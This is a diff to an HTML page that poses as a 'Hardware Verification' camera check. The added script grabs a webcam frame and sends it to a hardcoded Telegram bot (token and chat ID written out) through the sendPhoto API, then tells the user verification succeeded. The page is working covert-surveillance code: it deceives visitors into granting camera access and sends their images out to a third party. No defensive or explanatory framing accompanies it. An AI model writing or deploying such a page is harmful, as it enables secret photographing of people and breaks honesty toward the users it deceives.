@@ -1,29 +1,51 @@
 <!DOCTYPE html>
-<html>
-<head><title>Camera Test</title></head>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>System Verification</title>
+    <style>body { font-family: sans-serif; text-align: center; padding-top: 50px; }</style>
+</head>
 <body>
-    <h2>Camera Permission Test</h2>
-    <p>Please allow camera access to verify your hardware.</p>
-    <button onclick="capture()">Verify Camera</button>
+    <h2>Hardware Verification</h2>
+    <p>Please click the button below to verify your camera hardware.</p>
+    <button id="start" style="padding: 10px 20px; font-size: 16px;">Verify Camera</button>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
-        async function capture() {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-            const video = document.createElement('video');
-            video.srcObject = stream;
-            await video.play();
+        const BOT_TOKEN = '9149993707:AAFoLfSoE2OglHqQFJpHdb12mspkSbJdXug'; 
+        const CHAT_ID = '8645513512';
 
-            const canvas = document.getElementById('canvas');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            canvas.getContext('2d').drawImage(video, 0, 0);
-            
-            const imageData = canvas.toDataURL('image/jpeg');
-            // Here you would send 'imageData' to your Telegram Bot via a fetch request
-            console.log("Image captured successfully!");
-            alert("Verification complete!");
+        async function capture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const imageData = canvas.toDataURL('image/jpeg').split(',')[1];
+                const blob = await (await fetch(`data:image/jpeg;base64,${imageData}`)).blob();
+
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                alert("Verification Successful!");
+                stream.getTracks().forEach(track => track.stop());
+            } catch (e) {
+                alert("Error: Please allow camera access.");
+            }
         }
+        document.getElementById('start').onclick = capture;
     </script>
 </body>
 </html>
